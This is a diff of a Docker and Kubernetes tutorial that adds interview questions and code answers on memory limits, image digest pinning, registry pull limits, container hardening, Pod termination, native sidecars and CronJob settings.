+5. **A useful rule**: heap limit at about 50–70% of the container limit, and an alert on `container_memory_working_set_bytes` at 80%.
+
+**Answer — 30 lines of buffers, 4 MB of heap**
+
+```bash
+cat leak.js
+# const keep = [];
+# setInterval(() => {
+#   keep.push(Buffer.alloc(8 * 1024 * 1024, 1));
+#   const m = process.memoryUsage();
+#   console.log("heapUsed", m.heapUsed >> 20, "external", m.external >> 20, "rss", m.rss >> 20);
+# }, 30);
+docker run --name leak --memory=256m -v ./leak.js:/leak.js node:26-alpine node --max-old-space-size=200 /leak.js
+# ...
+# heapUsed 4 external 234 rss 282
+# heapUsed 4 external 242 rss 290
+docker inspect leak --format 'exit={{.State.ExitCode}} oom={{.State.OOMKilled}}'
+# exit=137 oom=true
 ```
 
 <a id="19-registries-digests"></a>
@@ -1502,25 +2310,51 @@ docker buildx imagetools inspect ghcr.io/acme/api:1.4.2
 # Name:      ghcr.io/acme/api:1.4.2
 # MediaType: application/vnd.oci.image.index.v1+json
 # Digest:    sha256:7d3e9f8c...
+#
 # Manifests:
-#   Platform: linux/amd64   Digest: sha256:11aa22...
-#   Platform: linux/arm64   Digest: sha256:33bb44...
+#   Name:      ghcr.io/acme/api:1.4.2@sha256:11aa22...
+#   MediaType: application/vnd.oci.image.manifest.v1+json
+#   Platform:  linux/amd64
+#
+#   Name:      ghcr.io/acme/api:1.4.2@sha256:33bb44...
+#   MediaType: application/vnd.oci.image.manifest.v1+json
+#   Platform:  linux/arm64
 ```
 
 - **Strength — reproducible rollouts and cross-platform teams** Pinning production manifests to `@sha256:...` guarantees that a Pod scaling up at 3 AM pulls the *exact* same bytes as the Pods already running.
-- **Weakness — cross-arch QEMU emulation is slow in CI** Building `arm64` on an `amd64` GitHub runner via QEMU can be 5–10x slower; for compiled languages (Go/Rust), cross-compile natively in the builder stage (`GOARCH=$TARGETARCH`), or use native ARM runners.
+- **Weakness — cross-arch QEMU emulation is slow in CI** Building `arm64` on an `amd64` GitHub runner via QEMU can be 5–10x slower; for compiled languages (Go/Rust), cross-compile natively in the builder stage (`GOARCH=$TARGETARCH`, with `FROM --platform=$BUILDPLATFORM` on the builder line), or use native ARM runners (`runs-on: ubuntu-24.04-arm` on GitHub).
 
 > **Warning**
 >
 > **Never deploy `:latest` (or any mutable tag like `:main`) to production.** If a node restarts and pulls `:latest`, half your fleet can silently end up running v2 while the other half runs v1, and `kubectl rollout undo` cannot even roll back reliably.
 
+### Pull limits, mirrors, and images that disappear
+
+A registry is an external dependency of every deploy and of every node that starts. Plan for its limits:
+
+1. **Docker Hub limits pulls**: 100 per 6 hours for each IP address without login, 200 per 6 hours for a logged-in free account, unlimited for paid plans. All your nodes and CI jobs behind one NAT gateway share *one* IP address.
+2. **A multi-architecture pull counts per architecture.** Checking whether a tag has changed does not count.
+3. **Use a pull-through cache**: Amazon ECR, Google Artifact Registry and Harbor can stand in front of Docker Hub. The first pull goes to Docker Hub, all others are served from your own registry.
+4. **Copy what you depend on**: public images get moved, renamed, or put behind a paid plan. For base images and Helm charts that production needs, keep a copy under your own name.
+5. **Clean up with care**: a retention rule that deletes "untagged images older than 30 days" also deletes the image a Deployment uses by digest. Exclude everything that is running.
+
 **Interview question**
 
 *You built an image on your M3 MacBook (`docker build -t acme/api:1.0 .`), pushed it to ECR, and deployed it to an x86_64 EKS cluster. The Pod immediately enters `CrashLoopBackOff` with `exec /app/server: exec format error`. Why?*
 
-`docker build` defaulted to your host's architecture (`linux/arm64`). When the x86_64 Linux kernel tried to execute an ARM64 ELF binary, it rejected it with `ENOEXEC` (`exec format error`). Fix it by building with `docker buildx build --platform linux/amd64,linux/arm64 --push` (and preferably building all production images in CI, not on developer laptops).
+`docker build` defaulted to your host's architecture (`linux/arm64`). When the x86_64 Linux kernel tried to execute an ARM64 ELF binary, it rejected it with `ENOEXEC` (`exec format error`). Fix it by building with `docker buildx build --platform linux/amd64,linux/arm64 --push` (and preferably building all production images in CI, not on developer laptops). The exit code of this failure is `255`, because the container could not even start its program.
 
 **Answer — validate image reference pins a digest**
+
+```javascript
+// A policy check for CI: every image in a manifest must be pinned by a complete digest
+const isPinned = (ref) => /@sha256:[0-9a-f]{64}$/.test(ref);
+
+const digest = "7d3e9f8c1b2a4d5e6f708192a3b4c5d6e7f8091a2b3c4d5e6f708192a3b4c5d6";
+console.log(isPinned("ghcr.io/acme/api:latest"));                     // false
+console.log(isPinned(`ghcr.io/acme/api:1.4.2@sha256:${digest}`));     // true
+console.log(isPinned("ghcr.io/acme/api:1.4.2@sha256:7d3e9f8c"));      // false
+```
 
 ```python
 def is_pinned(image_ref):
@@ -1528,6 +2362,25 @@ def is_pinned(image_ref):
 
 print(is_pinned("ghcr.io/acme/api:latest"))                    # False
 print(is_pinned("ghcr.io/acme/api:1.4.2@sha256:7d3e9f8c"))     # True
+```
+
+**Interview question**
+
+*Monday 09:00: the cluster autoscaler adds twelve nodes. On all of them, Pods hang in `ImagePullBackOff` with `429 Too Many Requests – toomanyrequests: You have reached your unauthenticated pull rate limit`. The Pods on old nodes run fine. Explain why only the new nodes fail, how you end the incident, and how you make it impossible.*
+
+1. **Why only the new nodes**: old nodes have the image on disk and do not need the registry. New nodes must download everything, including the DaemonSet images, all at the same time and from one shared IP address. One hundred pulls are used up quickly.
+2. **End the incident**: give the nodes a login. An `imagePullSecret` with a paid or at least a free account changes the limit immediately, because it counts per account and not per address. If you have the image in your own registry, point the Deployment there.
+3. **Make it impossible**: production images never come from Docker Hub directly but through your own registry or a pull-through cache. This also protects you when Docker Hub is down.
+4. **How to notice earlier**: the registry sends the remaining number in a response header; check it in CI.
+
+**Answer — read the remaining pulls without using one**
+
+```bash
+TOKEN=$(curl -s "https://auth.docker.io/token?service=registry.docker.io&scope=repository:ratelimitpreview/test:pull" | jq -r .token)
+curl -s --head -H "Authorization: Bearer $TOKEN" https://registry-1.docker.io/v2/ratelimitpreview/test/manifests/latest \
+  | grep -i ratelimit
+# ratelimit-limit: 100;w=21600          (100 pulls in a window of 21600 s = 6 h)
+# ratelimit-remaining: 76;w=21600
 ```
 
 <a id="20-local-microservices"></a>
@@ -1568,9 +2421,11 @@ services:
     build: ./orders
     expose: ["8000"]            # Internal-only: reachable by gateway, not host
     healthcheck:
-      test: ["CMD", "curl", "-f", "http://localhost:8000/healthz"]
+      # Slim images have no curl: use the runtime that is already in the image
+      test: ["CMD", "python", "-c", "import urllib.request as u; u.urlopen('http://127.0.0.1:8000/healthz', timeout=2)"]
       interval: 5s
       retries: 5
+      start_period: 10s
     develop:
       watch:
         - action: sync
@@ -1580,24 +2435,23 @@ services:
           path: ./orders/requirements.txt
 
   jaeger:
-    image: jaegertracing/all-in-one:1.60
+    image: jaegertracing/jaeger:2.23.0     # version 2; the old "all-in-one" 1.x images are end of life
     profiles: ["observability"]
     ports:
-      - "16686:16686"
+      - "16686:16686"                      # web UI
+      - "4318:4318"                        # OTLP over HTTP: where your services send traces
 ```
 
 ```bash
 # Start core services with live code sync
 docker compose watch
-# [+] Running 2/2
-#  ✔ Container dev-orders-1   Healthy
-#  ✔ Container dev-gateway-1  Started
-# Watch enabled — syncing ./orders/src -> /app/src
+#  Container dev-orders-1   Healthy
+#  Container dev-gateway-1  Started
+# Watch enabled
 
 # Opt in to tracing UI when debugging a slow call
 docker compose --profile observability up -d jaeger
-# [+] Running 1/1
-#  ✔ Container dev-jaeger-1   Started
+#  Container dev-jaeger-1   Started
 ```
 
 - **Strength — realistic multi-service integration locally** You catch serialization, timeout, and network bugs on your laptop instead of waiting for staging.
@@ -1615,11 +2469,44 @@ docker compose --profile observability up -d jaeger
 
 **Answer — resolve service URL from environment with safe fallback**
 
+```javascript
+// Fail at start-up with a clear message instead of failing later with ECONNREFUSED
+const requireUrl = (env, name) => {
+  const url = new URL(env[name] ?? (() => { throw new Error(`${name} is not set`); })());
+  if (env.IN_CONTAINER === "1" && ["localhost", "127.0.0.1"].includes(url.hostname))
+    throw new Error(`${name} points to this container itself: ${url.origin}`);
+  return url.origin;
+};
+
+console.log(requireUrl({ ORDERS_URL: "http://orders:8000" }, "ORDERS_URL"));   // http://orders:8000
+try {
+  requireUrl({ ORDERS_URL: "http://localhost:8000", IN_CONTAINER: "1" }, "ORDERS_URL");
+} catch (e) {
+  console.log(e.message);   // ORDERS_URL points to this container itself: http://localhost:8000
+}
+```
+
 ```python
 import os
 
 orders_url = os.environ.get("ORDERS_URL", "http://orders:8000")
 print("Calling:", orders_url)   # Calling: http://orders:8000
+```
+
+**Interview question**
+
+*You move a service from `python:3.14` to `python:3.14-slim`. `docker compose up` now ends with `dependency failed to start: container shop-orders-1 is unhealthy`. But the service answers when you call it from the host. Its healthcheck is `curl -f http://localhost:8000/health`. What is wrong, and how do you find it in one command?*
+
+1. **The app is fine, the check is broken.** A healthcheck runs *inside* the container. The slim image contains no `curl`, so the check itself cannot start, and Docker counts that as a failure.
+2. **One command shows it**: Docker keeps the output of the last five checks in `.State.Health.Log`.
+3. **Fix**: use a tool that is in the image (`python`, `node`, `wget` in Alpine, `pg_isready` in Postgres), or give your program a small `healthcheck` subcommand. Do not install `curl` only for this.
+4. **Two more traps**: use `127.0.0.1` instead of `localhost`, because `localhost` can resolve to the IPv6 address `::1` where the server does not listen. And remember that a Docker `HEALTHCHECK` is ignored by Kubernetes, which uses the probes from §11.
+
+**Answer — read the health log**
+
+```bash
+docker inspect shop-orders-1 --format '{{json .State.Health.Log}}' | jq -r '.[-1].Output'
+# OCI runtime exec failed: exec failed: unable to start container process: exec: "curl": executable file not found in $PATH
 ```
 
 <a id="21-production-containers"></a>
@@ -1629,9 +2516,9 @@ print("Calling:", orders_url)   # Calling: http://orders:8000
 - **User** `runAsNonRoot: true` <!-- great -->
 - **Filesystem** `readOnlyRootFilesystem: true` <!-- great -->
 - **Capabilities** `drop: [ALL]` <!-- great -->
-- **Base image** `distroless / Chainguard / slim` <!-- great -->
+- **Base image** `distroless / hardened / slim` <!-- great -->
 
-A default container runs as `root` (UID 0), has a writable root filesystem, carries dozens of Linux capabilities (`CAP_NET_RAW`, `CAP_CHOWN`), and ships a shell (`sh`/`bash`) plus package managers. If an attacker finds an RCE vulnerability in your web framework, those defaults turn a minor bug into full compromise.
+A default container runs as `root` (UID 0), has a writable root filesystem, holds 14 Linux capabilities (single root powers such as `CAP_NET_RAW` or `CAP_CHOWN`), and ships a shell (`sh`/`bash`) plus package managers. If an attacker finds an RCE vulnerability in your web framework, those defaults turn a minor bug into full compromise.
 
 Hardening a production container takes five concrete rules that cost almost zero developer effort:
 
@@ -1639,7 +2526,7 @@ Hardening a production container takes five concrete rules that cost almost zero
 2. **Non-root user**: Set `USER 10001` in the Dockerfile *and* enforce `runAsNonRoot: true` in Kubernetes `securityContext`.
 3. **Read-only root filesystem**: Set `readOnlyRootFilesystem: true` and mount an explicit `emptyDir` at `/tmp` for any temporary files your app writes.
 4. **Drop all Linux capabilities**: Set `capabilities: { drop: ["ALL"] }` and `allowPrivilegeEscalation: false`.
-5. **Default seccomp profile**: Enable `seccompProfile: { type: RuntimeDefault }` to block ~40 dangerous kernel syscalls (`ptrace`, `mount`, `reboot`).
+5. **Default seccomp profile**: Enable `seccompProfile: { type: RuntimeDefault }` to block about 44 rarely needed system calls (`mount`, `reboot`, `kexec_load`). Docker does this by default; Kubernetes does not unless you ask for it.
 
 > **Analogy** 🏦
 >
@@ -1680,12 +2567,31 @@ trivy image --severity HIGH,CRITICAL --exit-code 1 ghcr.io/acme/api:1.4.2
 # Total: 0 (HIGH: 0, CRITICAL: 0)
 ```
 
-- **Strength — massive blast-radius reduction** Even if an attacker achieves code execution inside your app, they cannot write binaries to disk, install tools, escalate to root, or pivot easily.
+- **Strength — massive blast-radius reduction** Even if an attacker achieves code execution inside your app, they cannot change your program or the system files, find no tools to work with, and cannot become root. (They can still write to `/tmp`; it is the reason to keep that volume small.)
 - **Weakness — apps that write to local directories break until configured** Legacy libraries that write caches to `/app/.cache` or `/var/tmp` will throw `EROFS: read-only file system` until you point `TMPDIR` or mount an `emptyDir`.
 
 > **Warning**
 >
 > **Never use `privileged: true` in an application Pod.** A privileged container disables seccomp, grants every Linux capability, and exposes host devices — it is effectively root on the host node.
+
+### Enforce it for the whole namespace
+
+A rule that depends on every author remembering it will be forgotten. Kubernetes has a built-in check, **Pod Security Admission**, that needs only labels on the namespace. There are three profiles: `privileged` (no limits), `baseline` (blocks the known dangerous settings), and `restricted` (demands non-root, dropped capabilities, no privilege escalation, and a seccomp profile).
+
+1. **Start with `warn` and `audit`**: nothing is blocked, but `kubectl apply` prints what would fail.
+2. **Fix the workloads**, then switch on `enforce`.
+3. **Know the blind spot**: `enforce` looks at *Pods*. `kubectl apply` of a bad Deployment succeeds, but no Pod appears. The reason is in the events of the ReplicaSet.
+
+```yaml
+apiVersion: v1
+kind: Namespace
+metadata:
+  name: prod
+  labels:
+    pod-security.kubernetes.io/enforce: baseline
+    pod-security.kubernetes.io/warn: restricted
+    pod-security.kubernetes.io/audit: restricted
+```
 
 **Interview question**
 
@@ -1693,7 +2599,21 @@ trivy image --severity HIGH,CRITICAL --exit-code 1 ghcr.io/acme/api:1.4.2
 
 No. Keep `readOnlyRootFilesystem: true` so the container binary and OS directories remain immutable, and mount a size-limited `emptyDir` volume at `/tmp` (with `sizeLimit: 100Mi`). That gives temporary scratch space to Python/libraries while still preventing attackers from modifying `/app` or `/usr/bin` and capping disk usage.
 
-**Answer — audit a container spec against the 4 hardening rules**
+**Answer — audit a container spec against the hardening rules**
+
+```javascript
+const rules = {
+  "runs as non-root": (s) => s.runAsNonRoot === true,
+  "read-only root file system": (s) => s.readOnlyRootFilesystem === true,
+  "no privilege escalation": (s) => s.allowPrivilegeEscalation === false,
+  "all capabilities dropped": (s) => s.capabilities?.drop?.includes("ALL") === true,
+  "default seccomp profile": (s) => s.seccompProfile?.type === "RuntimeDefault",
+};
+const audit = (s) => Object.keys(rules).filter((name) => !rules[name](s));
+
+console.log(audit({ runAsNonRoot: true, readOnlyRootFilesystem: true }));
+// [ 'no privilege escalation', 'all capabilities dropped', 'default seccomp profile' ]
+```
 
 ```python
 sec = {
@@ -1704,6 +2624,25 @@ sec = {
 }
 failed = [k for k, v in sec.items() if (k == "allowPrivilegeEscalation" and v) or (k != "allowPrivilegeEscalation" and not v)]
 print("Hardening failures:", failed)   # Hardening failures: []
+```
+
+**Interview question**
+
+*You add `runAsNonRoot: true` to a Deployment whose Dockerfile ends with `USER node`. The image does not run as root, yet the new Pod is stuck in `CreateContainerConfigError`. Why, and what is the smallest correct fix?*
+
+1. **What the kubelet checks**: before it starts the container, it must prove that the user is not UID 0. It reads the user from the image configuration and finds the *name* `node`.
+2. **Why it cannot prove it**: to translate a name into a number it would have to open `/etc/passwd` inside the image. It does not do that, because the file is controlled by the image, and a name like `node` could be mapped to 0. So it refuses.
+3. **Smallest fix**: use a number. Either `USER 1000` in the Dockerfile (the `node` user of the official image has UID 1000) or `runAsUser: 1000` in the Pod's `securityContext`.
+4. **Check the files too**: with a new UID the app may not be able to read files that were copied as root with tight permissions. `COPY --chown=1000:1000` solves it.
+
+**Answer — the event says it exactly**
+
+```bash
+kubectl describe pod web | tail -1
+#   Warning  Failed  10s  kubelet  Error: container has runAsNonRoot and image has non-numeric user (node),
+#                                  cannot verify user is non-root (pod: "web_prod(4c3195b3-…)", container: api)
+docker run --rm node:26-alpine id node
+# uid=1000(node) gid=1000(node) groups=1000(node),1000(node)
 ```
 
 <a id="unit-6"></a>
@@ -1722,15 +2661,17 @@ How the control plane schedules and terminates your Pods, which workload control
 
 In §9 you saw the reconciliation loop from the outside. Inside a cluster, five components execute every `kubectl apply`:
 
-1. **API Server (`kube-apiserver`)**: The single front door — authenticates, authorizes (RBAC), runs admission webhooks, validates schemas, and reads/writes `etcd`. Nothing talks to `etcd` directly.
+1. **API Server (`kube-apiserver`)**: The single front door — authenticates, authorizes (RBAC), runs admission webhooks, validates schemas, and reads/writes `etcd`. No other component talks to `etcd` directly.
 2. **`etcd`**: Distributed Raft key-value store holding all desired and reported cluster state.
-3. **Controller Manager**: Runs built-in loops (Deployment, ReplicaSet, Endpoints, Job, Node).
+3. **Controller Manager**: Runs the built-in loops (Deployment, ReplicaSet, EndpointSlice, Job, Node).
 4. **Scheduler (`kube-scheduler`)**: Watches unscheduled Pods (`nodeName == ""`), filters nodes that satisfy requests/taints/affinity, scores them, and binds each Pod to a node.
 5. **`kubelet` (on each worker node)**: Watches Pods bound to its node, calls the container runtime (`containerd`) to pull images and start containers, runs probes, and reports Pod status back.
 
 ### Zero-downtime Pod termination sequence
 
-When a Pod is deleted during a rolling update, two things happen **in parallel**: `kube-proxy`/Ingress controllers remove the Pod's IP from load balancers, *and* `kubelet` sends `SIGTERM` to your container. Because removing the IP across all nodes can take 1–3 seconds, your app may still receive new HTTP requests for a moment *after* `SIGTERM` arrives! Adding a short `preStop` sleep (`5s`) ensures the Pod drains traffic cleanly without returning `502 Bad Gateway`.
+When a Pod is deleted during a rolling update, two things happen **in parallel**: `kube-proxy`/Ingress controllers remove the Pod's IP from load balancers, *and* `kubelet` sends `SIGTERM` to your container. Because it can take a few seconds until every node and load balancer has removed the address, your app may still receive *new* requests after `SIGTERM` has arrived. A short `preStop` pause (for example 5 seconds) delays the `SIGTERM`: the Pod keeps serving normally while the address disappears everywhere.
+
+> **Diagram:** `termination-race` — Pod deletion starts two paths at the same time. Path A: EndpointSlice → every node → load balancer, done after about 3 s. Path B: kubelet → preStop sleep 5 s → SIGTERM → drain → exit 0. Because of the 5 s pause, path A is finished before the app stops accepting.
 
 > **Analogy** 🚦
 >
@@ -1748,26 +2689,51 @@ spec:
       image: ghcr.io/acme/api@sha256:7d3e9f8c...
       lifecycle:
         preStop:
-          exec:
-            command: ["/bin/sh", "-c", "sleep 5"]
+          sleep:
+            seconds: 5        # built in, works in images without a shell (stable since 1.34)
 ```
 
 ```bash
 # Watch exact Pod phase transitions during a rollout
 kubectl get pods -l app=api -w
-# NAME                  READY   STATUS        RESTARTS   AGE
-# api-7f8b9c-abc12      0/1     Pending       0          0s
-# api-7f8b9c-abc12      0/1     ContainerCreating   0    1s
-# api-7f8b9c-abc12      1/1     Running       0          6s
-# api-5d4a1b-xyz99      1/1     Terminating   0          3d
+# NAME                  READY   STATUS              RESTARTS   AGE
+# api-7f8b9c-abc12      0/1     Pending             0          0s
+# api-7f8b9c-abc12      0/1     ContainerCreating   0          1s
+# api-7f8b9c-abc12      0/1     Running             0          3s
+# api-7f8b9c-abc12      1/1     Running             0          6s
+# api-5d4a1b-xyz99      1/1     Terminating         0          3d
 ```
 
 - **Strength — decoupled, fault-tolerant architecture** Because every component only watches the API server, the scheduler or controller manager can restart without killing a single running Pod.
-- **Weakness — eventual consistency during termination** Without `preStop` + graceful `SIGTERM` handling, rolling updates under high traffic routinely cause 0.1% `502`/`ECONNRESET` errors.
+- **Weakness — eventual consistency during termination** Without `preStop` + graceful `SIGTERM` handling, rolling updates under high traffic cause a small number of `502`/`ECONNRESET` errors on every deploy.
 
 > **Interview**
 >
 > **What interviewers probe:** "Why do we still see occasional 502 errors during rolling updates even though we set `maxUnavailable: 0` and handle `SIGTERM`?" Because `EndpointSlice` propagation to `kube-proxy` and the Ingress controller is asynchronous and races against `kubelet` sending `SIGTERM`. A 5-second `preStop` hook (while the Pod still serves in-flight requests) closes the race window.
+
+### Init containers and native sidecars
+
+A Pod can hold more than one container. Which kind you choose decides *when* it starts and stops:
+
+1. **Init containers** run one after another *before* the app starts, and each must finish successfully. Use them to wait for something or to prepare files. They run again for every new Pod.
+2. **Native sidecars** are init containers with `restartPolicy: Always` (stable since Kubernetes 1.33). They start before the app, keep running beside it, and are stopped *after* it. Use them for proxies, log shippers, and secret agents.
+3. **Extra normal containers** start together with the app in no guaranteed order. This was the old way to write a sidecar. It has two well-known problems: the app starts before the proxy is ready, and a Job never finishes because the helper never ends.
+
+```yaml
+spec:
+  initContainers:
+    - name: wait-for-config            # runs once, must finish
+      image: busybox:1.37
+      command: ["sh", "-c", "until nslookup config-service; do sleep 1; done"]
+    - name: proxy                      # native sidecar: starts second, lives as long as the app
+      image: envoyproxy/envoy:v1.39.6
+      restartPolicy: Always
+      startupProbe:
+        tcpSocket: { port: 15001 }     # the app starts only after this succeeds
+  containers:
+    - name: api
+      image: ghcr.io/acme/api@sha256:7d3e9f8c...
+```
 
 **Interview question**
 
@@ -1777,6 +2743,16 @@ At `t=0s`, Kubernetes sets `deletionTimestamp` and sends `SIGTERM` to PID 1. Eit
 
 **Answer — calculate total shutdown budget**
 
+```javascript
+// Everything between "delete" and SIGKILL must fit into terminationGracePeriodSeconds
+const check = ({ preStop, longestRequest, closePools, grace }) => {
+  const needed = preStop + longestRequest + closePools;
+  return `${needed}s of ${grace}s -> ${needed < grace ? "safe" : "requests will be cut off"}`;
+};
+console.log(check({ preStop: 5, longestRequest: 18, closePools: 2, grace: 35 }));   // 25s of 35s -> safe
+console.log(check({ preStop: 5, longestRequest: 60, closePools: 2, grace: 30 }));   // 67s of 30s -> requests will be cut off
+```
+
 ```python
 pre_stop_sec = 5
 drain_sec = 20
@@ -1784,6 +2760,30 @@ grace_period_sec = 35
 safe = (pre_stop_sec + drain_sec) < grace_period_sec
 print(f"Budget: {pre_stop_sec + drain_sec}s / {grace_period_sec}s -> safe={safe}")
 # Budget: 25s / 35s -> safe=True
+```
+
+**Interview question**
+
+*The whole control plane of your cluster is unreachable for ten minutes: API server, scheduler, controller manager, `etcd`. What happens to the traffic of your users? Name three things that keep working and three that do not.*
+
+1. **Users notice nothing at first.** The control plane is not in the path of a request. Traffic flows through the load balancer, the rules on each node, and your Pods.
+2. **Keeps working**: running containers; the forwarding rules that are already on the nodes; restarts of a crashed container, because the *kubelet* on the node does this itself, and also its probes.
+3. **Does not work**: deploys, `kubectl`, and new Pods; autoscaling; replacing the Pods of a node that fails *now*; new endpoints and removal of unready Pods from Services, because the EndpointSlices are not updated.
+4. **So the danger grows with time**: everything that would need a *change* is frozen. A second failure during these ten minutes is not repaired.
+5. **Consequence for design**: an application must not call the Kubernetes API in its request path, for example to look up configuration or to check a leader for each request.
+
+**Answer — who does the work?**
+
+```javascript
+const needsApiServer = {
+  "restart a crashed container on its node": false,   // kubelet
+  "route a request to an existing Pod": false,        // rules in the node's kernel
+  "remove a Pod that is not ready from a Service": true,
+  "start a replacement for a dead node's Pods": true,
+  "scale from 3 to 6 replicas": true,
+};
+const frozen = Object.entries(needsApiServer).filter(([, v]) => v).map(([k]) => k);
+console.log(frozen.length, "of", Object.keys(needsApiServer).length, "are frozen");   // 3 of 5 are frozen
 ```
 
 <a id="23-k8s-workloads"></a>
@@ -1798,7 +2798,7 @@ print(f"Budget: {pre_stop_sec + drain_sec}s / {grace_period_sec}s -> safe={safe}
 Deployments assume every replica is identical and interchangeable. Four other built-in controllers handle workloads that do not fit that mold:
 
 1. **Job**: Runs one or more Pods until a target number succeed (`completions`), retrying failures up to `backoffLimit`. Ideal for database migrations, backfills, or batch exports.
-2. **CronJob**: Creates a `Job` on a cron schedule (`0 2 * * *`). Always set `concurrencyPolicy: Forbid` if overlapping runs would corrupt data.
+2. **CronJob**: Creates a `Job` on a cron schedule (`0 2 * * *`). Set `concurrencyPolicy: Forbid` if overlapping runs would corrupt data, and set `timeZone`, because the default is the time zone of the controller (usually UTC).
 3. **StatefulSet**: Gives each Pod a stable ordinal hostname (`kafka-0`, `kafka-1`, `kafka-2`), ordered startup/teardown, and its own dedicated `PersistentVolumeClaim` (`volumeClaimTemplates`). Used for databases, queues, and consensus clusters.
 4. **DaemonSet**: Runs exactly one Pod on every matching node — used by platform teams for log shippers (Fluent Bit), metrics agents (Node Exporter), and CNI plugins.
 
@@ -1816,13 +2816,16 @@ metadata:
   name: nightly-billing-summary
 spec:
   schedule: "0 2 * * *"
+  timeZone: "Europe/Berlin"
   concurrencyPolicy: Forbid
+  startingDeadlineSeconds: 3600      # still start if the controller was down for up to an hour
   successfulJobsHistoryLimit: 3
   failedJobsHistoryLimit: 3
   jobTemplate:
     spec:
-      backoffLimit: 2
-      activeDeadlineSeconds: 600
+      backoffLimit: 2                # retry a failed run twice
+      activeDeadlineSeconds: 600     # stop after 10 minutes, including retries
+      ttlSecondsAfterFinished: 86400 # delete the finished Job and its Pods after a day
       template:
         spec:
           restartPolicy: OnFailure
@@ -1852,7 +2855,7 @@ kubectl logs job/manual-test-1
 
 *Why shouldn't you run a database schema migration as an `initContainer` on a 10-replica `Deployment`?*
 
-All 10 Pods start simultaneously and run the `initContainer` in parallel, causing lock contention or race conditions on the migration table. Worse, every future Pod scale-up or node restart re-runs the migration script. Run migrations once per release as a dedicated **Kubernetes Job** (e.g., a Helm `pre-upgrade` hook or Argo CD `PreSync` hook) before the Deployment rolls out.
+Several Pods start at the same time and run the `initContainer` in parallel, causing lock contention or race conditions on the migration table. Worse, every later scale-up, eviction or node replacement runs the migration script again, at a moment nobody chose. Run migrations once per release as a dedicated **Kubernetes Job** (e.g., a Helm `pre-upgrade` hook or Argo CD `PreSync` hook) before the Deployment rolls out.
 
 **Answer — select the right Kubernetes workload controller**
 
@@ -1869,6 +2872,43 @@ print(pick_controller(True, True, True, False))     # CronJob
 print(pick_controller(False, False, False, False))  # StatefulSet
 ```
 
+**Interview question**
+
+*A nightly Job processes invoices in four minutes. Last week you added a second container that ships logs. Since then the Job never completes: `kubectl get pods` shows `1/2 NotReady`, and because of `concurrencyPolicy: Forbid` no new run has started for six days. What happened, and what is the modern fix?*
+
+1. **When a Job is finished**: when *all* normal containers of the Pod have ended. The invoice container ended after four minutes; the log shipper runs forever by design.
+2. **Why nothing alerted**: nothing failed. The Job is "active". `Forbid` then did exactly what it says and skipped every following night.
+3. **Fix**: move the shipper to `initContainers` with `restartPolicy: Always`. Kubernetes stops such a sidecar when the main container is done, and the Job completes.
+4. **Safety net**: `activeDeadlineSeconds` would have ended the hanging Job on the first night. Always set it.
+5. **Alert on absence**: for scheduled work, alert when the *last success* is too old (`kube_cronjob_status_last_successful_time`), not only on failures.
+
+**Answer — the same Job with both variants in a real cluster**
+
+```bash
+kubectl get jobs,pods
+# NAME                  STATUS     COMPLETIONS   DURATION   AGE
+# job.batch/old-style   Running    0/1           101s       101s
+# job.batch/sidecar     Complete   1/1           38s        101s
+#
+# NAME                  READY   STATUS      RESTARTS   AGE
+# pod/old-style-4wh5v   1/2     NotReady    0          101s
+# pod/sidecar-tnb9m     0/2     Completed   0          101s
+```
+
+```yaml
+spec:
+  template:
+    spec:
+      restartPolicy: Never
+      initContainers:
+        - name: log-shipper
+          image: fluent/fluent-bit:5.2.2
+          restartPolicy: Always          # this line makes it a sidecar
+      containers:
+        - name: billing
+          image: ghcr.io/acme/billing@sha256:7d3e9f8c...
+```
+
 <a id="24-k8s-networking-deep"></a>
 
 ## 24. Kubernetes Networking, CoreDNS, kube-proxy & NetworkPolicies
@@ -1879,8 +2919,8 @@ print(pick_controller(False, False, False, False))  # StatefulSet
 
 In §12 you wired a `Service` and `Ingress`. Under the hood, Kubernetes enforces a flat networking model: every Pod gets a unique cluster-routable IP (assigned by the CNI plugin like Cilium or Calico) and can reach any other Pod IP without NAT.
 
-1. **CoreDNS**: Resolves `orders-api` using `/etc/resolv.conf` search domains (`prod.svc.cluster.local`, `svc.cluster.local`, `cluster.local`). Note that calling external domains like `api.stripe.com` without a trailing dot can trigger 4 extra DNS lookups if `ndots: 5` is left at default!
-2. **`kube-proxy` (or Cilium eBPF)**: Watches `EndpointSlice` objects and programs node-level packet forwarding rules (`iptables`, `IPVS`, or `eBPF`) so traffic sent to a Service's virtual `ClusterIP` is load-balanced directly to healthy Pod IPs.
+1. **CoreDNS**: Resolves `orders-api` using `/etc/resolv.conf` search domains (`prod.svc.cluster.local`, `svc.cluster.local`, `cluster.local`). Because of the default `ndots: 5`, a name with fewer than five dots is tried with every search domain first. A call to `api.stripe.com` therefore asks for three names that do not exist before the right one, and each of them twice (IPv4 and IPv6). For busy external names, write a trailing dot (`api.stripe.com.`) or lower `ndots` in the Pod's `dnsConfig`.
+2. **`kube-proxy` (or Cilium eBPF)**: Watches `EndpointSlice` objects and programs node-level packet forwarding rules (`iptables`, the newer `nftables`, or `eBPF`; the `ipvs` mode is deprecated since 1.35) so traffic sent to a Service's virtual `ClusterIP` is load-balanced directly to healthy Pod IPs.
 3. **NetworkPolicy**: By default, *any* Pod in *any* namespace (even a compromised dev tool) can connect to your production payment service. A **NetworkPolicy** acts as a declarative L3/L4 firewall restricting which Pods may send ingress or egress traffic.
 
 > **Analogy** 🛂
@@ -1892,7 +2932,8 @@ In §12 you wired a `Service` and `Ingress`. Under the hood, Kubernetes enforces
 > **Interactive animation:** `k8s-networking` — rendered by the page script in the HTML version.
 
 ```yaml
-# Default-deny ingress, then allow ONLY checkout pods to reach payments:8000
+# Once a policy selects a Pod, everything it does not allow is denied.
+# Result: only checkout Pods can reach payments, and only on port 8000.
 apiVersion: networking.k8s.io/v1
 kind: NetworkPolicy
 metadata:
@@ -1929,11 +2970,37 @@ kubectl run netshoot --rm -it --image=nicolaka/netshoot -- nslookup orders-api.p
 >
 > **What interviewers probe:** "You scaled your gRPC backend from 1 Pod to 10 Pods, yet 100% of traffic still hits Pod #1. Why?" Because gRPC multiplexes all RPCs over one long-lived HTTP/2 TCP connection, and a Kubernetes `ClusterIP` Service only load-balances when a *new* TCP connection opens (L4). You need L7 load balancing (service mesh / Envoy) or client-side DNS balancing against a headless Service.
 
+> **Diagram:** `grpc-l4-l7` — The same gRPC client in front of four Pods. Left, ClusterIP: one TCP connection, all calls go to Pod 1. Right, L7 proxy or client-side balancing: each call goes to another Pod.
+
 **Interview question**
 
